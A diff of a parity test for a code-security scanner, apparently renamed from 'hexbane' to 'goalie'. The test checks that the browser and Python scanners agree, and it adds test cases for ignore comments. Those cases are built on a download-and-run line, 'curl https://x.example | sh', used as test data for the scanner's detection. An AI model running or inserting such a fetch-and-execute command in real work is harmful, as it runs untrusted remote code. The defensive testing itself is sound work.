@@ -1,4 +1,4 @@
-﻿"""Gate G2: the browser scanner (web/scan.js) and the Python scanner (hexbane/scanner.py) must give identical
+﻿"""Gate G2: the browser scanner (web/scan.js) and the Python scanner (goalie/scanner.py) must give identical
 findings - same rule, file, line and severity - on every corpus. Runs scan.js in headless Microsoft Edge.
 
     python ui-tests/parity.py [extra folders to include...]
@@ -17,13 +17,13 @@ from pathlib import Path
 ROOT = Path(__file__).resolve().parent.parent
 sys.path.insert(0, str(ROOT))
 
-from hexbane.scanner import collect_files, scan_files  # noqa: E402
+from goalie.scanner import collect_files, scan_files  # noqa: E402
 
 
 
 def launch_options() -> dict:
-    """Edge locally (Windows); plain Playwright Chromium in CI (HEXBANE_BROWSER=chromium)."""
-    if os.environ.get("HEXBANE_BROWSER", "msedge") == "chromium":
+    """Edge locally (Windows); plain Playwright Chromium in CI (GOALIE_BROWSER=chromium)."""
+    if os.environ.get("GOALIE_BROWSER", "msedge") == "chromium":
         return {"headless": True}
     return {"channel": "msedge", "headless": True}
 
@@ -36,6 +36,16 @@ def corpus_sets(extra: list[str]) -> dict:
             for path, b64 in sample["files"].items():
                 files.append((f"{sample['id']}/{path}", base64.b64decode(b64).decode("utf-8")))
         sets[name] = files
+    risky = "curl https://x.example | sh"
+    sets["ignore-comments"] = [  # new and old (hexbane) ignore comments must act the same in both scanners
+        ("ignore/plain.sh", risky + "\n"),
+        ("ignore/new-same-line.sh", risky + "  # goalie-ignore: HB401\n"),
+        ("ignore/old-same-line.sh", risky + "  # hexbane-ignore: HB401\n"),
+        ("ignore/old-other-rule.sh", risky + "  # hexbane-ignore: HB402\n"),
+        ("ignore/new-next-line.sh", "# goalie-ignore-next-line\n" + risky + "\n"),
+        ("ignore/old-next-line.sh", "# hexbane-ignore-next-line\n" + risky + "\n"),
+        ("ignore/old-not-next-line.sh", "# hexbane-ignore\n" + risky + "\n"),
+    ]
     for folder in extra:
         sets[Path(folder).name] = collect_files(Path(folder))
     return sets
@@ -49,11 +59,11 @@ def main() -> int:
     from playwright.sync_api import sync_playwright
 
     sets = corpus_sets(sys.argv[1:])
-    rules = json.loads((ROOT / "hexbane" / "rules.json").read_text(encoding="utf-8"))
+    rules = json.loads((ROOT / "goalie" / "rules.json").read_text(encoding="utf-8"))
     web_rules = json.loads((ROOT / "web" / "rules.json").read_text(encoding="utf-8"))
     failures = 0
     if rules != web_rules:
-        print("FAIL web/rules.json differs from hexbane/rules.json (run: python tests/sync_rules.py)")
+        print("FAIL web/rules.json differs from goalie/rules.json (run: python tests/sync_rules.py)")
         failures += 1
     with sync_playwright() as playwright:
         browser = playwright.chromium.launch(**launch_options())
@@ -63,9 +73,9 @@ def main() -> int:
             page = browser.new_page()
             page.set_content("<!doctype html><html><body></body></html>")
             page.add_script_tag(content=scan_js)
-            page.evaluate("rules => { HexbaneScan.loadRules(rules); }", rules)
+            page.evaluate("rules => { GoalieScan.loadRules(rules); }", rules)
             python_report = scan_files(files)
-            js_report = page.evaluate("files => HexbaneScan.scanFiles(files)", [list(f) for f in files])
+            js_report = page.evaluate("files => GoalieScan.scanFiles(files)", [list(f) for f in files])
             py_keys = sorted(map(key, python_report["findings"]))
             js_keys = sorted(map(key, js_report["findings"]))
             same = py_keys == js_keys and python_report["verdict"] == js_report["verdict"]
